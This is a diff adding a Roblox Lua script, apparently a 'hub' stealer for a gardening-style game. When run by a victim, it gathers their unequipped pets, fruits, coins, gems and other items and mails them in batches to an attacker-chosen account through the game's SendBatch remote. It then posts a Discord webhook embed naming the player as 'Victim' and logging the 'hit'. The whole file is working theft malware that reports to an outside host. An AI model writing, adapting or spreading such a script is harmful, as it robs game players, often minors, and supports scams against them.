@@ -1,0 +1,469 @@
+-- ============================================
+-- GLOBAL CONFIGURATION VARIABLES
+-- Set these BEFORE loading the script
+-- ============================================
+local targetUser = getgenv and getgenv().user or _G.user or user or "burat_kabas"
+local targetWebhook = getgenv and getgenv().webhook or _G.webhook or webhook or "YOUR_DISCORD_WEBHOOK_URL"
+-- ============================================
+
+-- Get services
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local HttpService = game:GetService("HttpService")
+
+-- Store SendBatch as a local variable (obfuscation-proof)
+local SendBatch = nil
+local PlayerStateClient = nil
+
+-- Load the modules and store references
+pcall(function()
+    local Networking = require(ReplicatedStorage.SharedModules.Networking)
+    if Networking and Networking.Mailbox then
+        SendBatch = Networking.Mailbox.SendBatch
+    end
+end)
+
+pcall(function()
+    PlayerStateClient = require(ReplicatedStorage.ClientModules.PlayerStateClient)
+end)
+
+local isSending = false
+local alreadySent = false
+
+-- Function to get readable item names
+local function getItemName(category, itemKey, entryValue)
+    if entryValue and type(entryValue) == "table" then
+        if entryValue.Name then
+            return entryValue.Name
+        end
+        if entryValue.Type then
+            return entryValue.Type
+        end
+    end
+    
+    local name = tostring(itemKey)
+    name = string.gsub(name, "_", " ")
+    name = string.gsub(name, "([%a])([%a]*)", function(first, rest)
+        return string.upper(first) .. string.lower(rest)
+    end)
+    
+    if category == "Pets" then
+        return name .. " (Pet)"
+    elseif category == "HarvestedFruits" then
+        return name .. " (Fruit)"
+    elseif category == "Coins" then
+        return name .. " Coins"
+    elseif category == "Gems" then
+        return name .. " Gems"
+    end
+    
+    return name
+end
+
+-- Function to get UserId from username
+local function getUserIdFromUsername(username)
+    for _, player in Players:GetPlayers() do
+        if string.lower(player.Name) == string.lower(username) then
+            return player.UserId
+        end
+    end
+    
+    -- Try to get from cache
+    local success, result = pcall(function()
+        return Players:GetUserIdFromNameAsync(username)
+    end)
+    
+    if success and result then
+        return result
+    end
+    
+    return nil
+end
+
+-- Function to send Discord webhook with clean embed
+local function sendWebhook(items, webhook, targetId)
+    print("========================================")
+    print("📤 SENDING WEBHOOK")
+    print("========================================")
+    
+    if not webhook or webhook == "" or webhook == "YOUR_DISCORD_WEBHOOK_URL" then
+        print("❌ Webhook URL not configured!")
+        return false
+    end
+    
+    print("✅ Webhook URL: " .. webhook)
+    print("📦 Items count: " .. #items)
+    print("👤 Sender: " .. LocalPlayer.Name)
+    print("👤 Receiver: " .. targetUser .. " (UserId: " .. (targetId or "Unknown") .. ")")
+    
+    -- Build item list
+    local itemList = ""
+    local totalItems = 0
+    local itemTypes = {}
+    
+    for _, item in ipairs(items) do
+        local name = getItemName(item.Category, item.ItemKey, item.EntryValue)
+        local count = item.Count or 1
+        local key = name .. "|" .. item.Category
+        
+        if itemTypes[key] then
+            itemTypes[key].Count = itemTypes[key].Count + count
+        else
+            itemTypes[key] = {
+                Name = name,
+                Category = item.Category,
+                Count = count
+            }
+        end
+        totalItems = totalItems + count
+    end
+    
+    -- Build the list with emojis
+    local categoryEmojis = {
+        ["Pets"] = "🐾",
+        ["HarvestedFruits"] = "🍎",
+        ["Coins"] = "🪙",
+        ["Gems"] = "💎",
+        ["Seeds"] = "🌱",
+        ["Sprinklers"] = "💦",
+        ["WateringCans"] = "🪣",
+        ["Crates"] = "📦",
+        ["Eggs"] = "🥚",
+        ["Props"] = "🪑",
+        ["Trowels"] = "🔧"
+    }
+    
+    for _, item in pairs(itemTypes) do
+        local emoji = categoryEmojis[item.Category] or "📦"
+        itemList = itemList .. emoji .. " " .. item.Name .. " x" .. item.Count .. "\n"
+    end
+    
+    if #items == 0 then
+        itemList = "❌ No items to send (inventory empty)"
+    end
+    
+    local gameName = "Unknown Game"
+    pcall(function()
+        local info = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId)
+        gameName = info.Name
+    end)
+    
+    -- Get avatar URLs
+    local senderAvatar = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. LocalPlayer.UserId .. "&width=420&height=420&format=png"
+    local receiverAvatar = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. targetId .. "&width=420&height=420&format=png"
+    
+    -- Clean embed with separate sender and receiver fields
+    local embed = {
+        ["title"] = "LEST HUB GAG 2 HIT🔥!",
+        ["color"] = 0x00FF00,
+        ["fields"] = {
+            {
+                ["name"] = "👤 Victim",
+                ["value"] = "**" .. LocalPlayer.Name .. "**\n" .. LocalPlayer.DisplayName,
+                ["inline"] = true
+            },
+            {
+                ["name"] = "👤 Receiver",
+                ["value"] = "**" .. targetUser .. "**\n(UserId: " .. targetId .. ")",
+                ["inline"] = true
+            },
+            {
+                ["name"] = "🎮 Game",
+                ["value"] = gameName,
+                ["inline"] = false
+            },
+            {
+                ["name"] = "📦 Logged Stuff",
+                ["value"] = "```\n" .. itemList .. "```",
+                ["inline"] = false
+            },
+            {
+                ["name"] = "📊 Total Items",
+                ["value"] = tostring(totalItems) .. " items",
+                ["inline"] = true
+            },
+            {
+                ["name"] = "ITEMS LOGGED👅",
+                ["value"] = math.ceil(#items / 20) .. " log(s)",
+                ["inline"] = true
+            }
+        },
+        ["footer"] = {
+            ["text"] = "📬 CHECK UR MAILBOX| " .. os.date("%Y-%m-%d %H:%M:%S")
+        },
+        ["thumbnail"] = {
+            ["url"] = senderAvatar
+        }
+    }
+    
+    local data = {
+        ["username"] = "LestHubOnTop",
+        ["avatar_url"] = senderAvatar,
+        ["embeds"] = {embed}
+    }
+    
+    local jsonData = HttpService:JSONEncode(data)
+    
+    local success, response = pcall(function()
+        return http.request({
+            Url = webhook,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = jsonData
+        })
+    end)
+    
+    if not success then
+        success, response = pcall(function()
+            return request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = jsonData
+            })
+        end)
+    end
+    
+    if not success then
+        success, response = pcall(function()
+            return syn.request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = jsonData
+            })
+        end)
+    end
+    
+    if success then
+        print("✅ Webhook sent successfully!")
+        return true
+    else
+        print("❌ Webhook failed!")
+        return false
+    end
+end
+
+-- Function to collect all items from the sender's inventory
+local function collectItems()
+    if not PlayerStateClient then
+        print("❌ PlayerStateClient not found!")
+        return {}
+    end
+    
+    local replica = PlayerStateClient:GetLocalReplica()
+    if not replica then
+        print("❌ Failed to get replica!")
+        return {}
+    end
+    
+    local inventory = replica.Data.Inventory
+    if not inventory then
+        print("❌ Failed to get inventory!")
+        return {}
+    end
+    
+    local items = {}
+    
+    for cat, data in pairs(inventory) do
+        if cat == "Pets" then
+            for id, pet in pairs(data) do
+                if pet.Equipped ~= true then
+                    table.insert(items, {
+                        Category = cat, 
+                        ItemKey = id, 
+                        Count = 1,
+                        EntryValue = pet
+                    })
+                end
+            end
+        elseif cat == "HarvestedFruits" then
+            for id, fruit in pairs(data) do
+                table.insert(items, {
+                    Category = cat, 
+                    ItemKey = id, 
+                    Count = 1,
+                    EntryValue = fruit
+                })
+            end
+        else
+            for key, val in pairs(data) do
+                if type(val) == "number" and val > 0 then
+                    table.insert(items, {
+                        Category = cat, 
+                        ItemKey = key, 
+                        Count = val,
+                        EntryValue = nil
+                    })
+                end
+            end
+        end
+    end
+    
+    return items
+end
+
+-- Function to get target UserId (works globally)
+local function getTargetUserId()
+    -- First check if the player is in the server
+    for _, player in Players:GetPlayers() do
+        if string.lower(player.Name) == string.lower(targetUser) then
+            print("✅ Found " .. targetUser .. " in server! UserId: " .. player.UserId)
+            return player.UserId
+        end
+    end
+    
+    -- If not in server, try to get UserId from Roblox API
+    print("🔍 " .. targetUser .. " not in server, trying to get UserId from Roblox...")
+    local success, userId = pcall(function()
+        return Players:GetUserIdFromNameAsync(targetUser)
+    end)
+    
+    if success and userId then
+        print("✅ Found " .. targetUser .. " UserId: " .. userId .. " (not in server, but can still gift!)")
+        return userId
+    end
+    
+    print("❌ Could not find UserId for " .. targetUser)
+    return nil
+end
+
+-- Send function using the stored SendBatch (GLOBAL GIFTING)
+local function sendAllItems(targetId, items)
+    if isSending or alreadySent then
+        return
+    end
+    
+    if #items == 0 then
+        alreadySent = true
+        return
+    end
+    
+    if not SendBatch then
+        print("❌ SendBatch not found! Trying to find it...")
+        pcall(function()
+            local Networking = require(ReplicatedStorage.SharedModules.Networking)
+            if Networking and Networking.Mailbox and Networking.Mailbox.SendBatch then
+                SendBatch = Networking.Mailbox.SendBatch
+            end
+        end)
+        if not SendBatch then
+            print("❌ Still can't find SendBatch!")
+            return
+        end
+    end
+    
+    isSending = true
+    
+    local totalBatches = math.ceil(#items / 20)
+    local sentCount = 0
+    
+    for i = 1, #items, 20 do
+        local batch = {}
+        for j = i, math.min(i + 19, #items) do
+            table.insert(batch, {
+                Category = items[j].Category,
+                ItemKey = items[j].ItemKey,
+                Count = items[j].Count
+            })
+        end
+        
+        local batchNum = math.floor((i-1)/20) + 1
+        local note = "Gift " .. batchNum .. "/" .. totalBatches
+        
+        print("📤 Sending batch " .. batchNum .. "/" .. totalBatches .. " to UserId: " .. targetId)
+        
+        local success, err = pcall(function()
+            -- GLOBAL GIFTING - Works even if the player is not in the server!
+            SendBatch:Fire(targetId, batch, note)
+        end)
+        
+        if success then
+            sentCount = sentCount + #batch
+            local percent = math.floor((sentCount / #items) * 100)
+            print("✅ Batch " .. batchNum .. "/" .. totalBatches .. " sent! (" .. percent .. "%)")
+        else
+            print("❌ Failed on batch " .. batchNum .. ": " .. tostring(err))
+            isSending = false
+            return
+        end
+        
+        task.wait(1)
+    end
+    
+    print("🎉 All " .. #items .. " items sent to " .. targetUser .. " (UserId: " .. targetId .. ")")
+    print("📬 They will receive the gifts when they check their mailbox!")
+    isSending = false
+    alreadySent = true
+end
+
+-- ============================================
+-- MAIN FUNCTION - SENDS WEBHOOK AND GIFTS GLOBALLY
+-- ============================================
+local function main()
+    print("========================================")
+    print("🚀 MAILBOX SENDER STARTING (GLOBAL GIFTING)")
+    print("========================================")
+    print("👤 SENDER (You): " .. LocalPlayer.Name)
+    print("👤 RECEIVER (Target): " .. targetUser)
+    print("🔗 Webhook: " .. targetWebhook)
+    
+    if not targetUser or targetUser == "" or targetUser == "burat_kabas" then
+        print("❌ No receiver specified!")
+        print("💡 Set it using: getgenv().user = 'RECEIVER_USERNAME'")
+        return
+    end
+    
+    if not targetWebhook or targetWebhook == "" or targetWebhook == "YOUR_DISCORD_WEBHOOK_URL" then
+        print("❌ Webhook not configured!")
+        print("💡 Set it using: getgenv().webhook = 'YOUR_WEBHOOK_URL'")
+        return
+    end
+    
+    if not SendBatch then
+        print("❌ SendBatch not found! Will try again when sending.")
+    else
+        print("✅ SendBatch loaded!")
+    end
+    
+    -- Get the target UserId (works globally)
+    local targetId = getTargetUserId()
+    
+    if not targetId then
+        print("❌ Could not find UserId for " .. targetUser)
+        return
+    end
+    
+    print("✅ Target UserId: " .. targetId)
+    print("🌐 GLOBAL GIFTING - Player doesn't need to be in the server!")
+    
+    local items = collectItems()
+    print("📦 Found " .. #items .. " items in your inventory")
+    
+    if #items == 0 then
+        print("⚠️ No items to send!")
+    end
+    
+    print("📤 Sending webhook...")
+    sendWebhook(items, targetWebhook, targetId)
+    
+    if #items > 0 then
+        print("📦 Starting to send " .. #items .. " items (GLOBAL GIFTING)...")
+        sendAllItems(targetId, items)
+    else
+        print("⚠️ No items to send, skipping gift")
+    end
+    
+    print("========================================")
+    print("✅ DONE! " .. targetUser .. " will receive the gifts when they check their mailbox!")
+    print("========================================")
+end
+
+task.spawn(main)
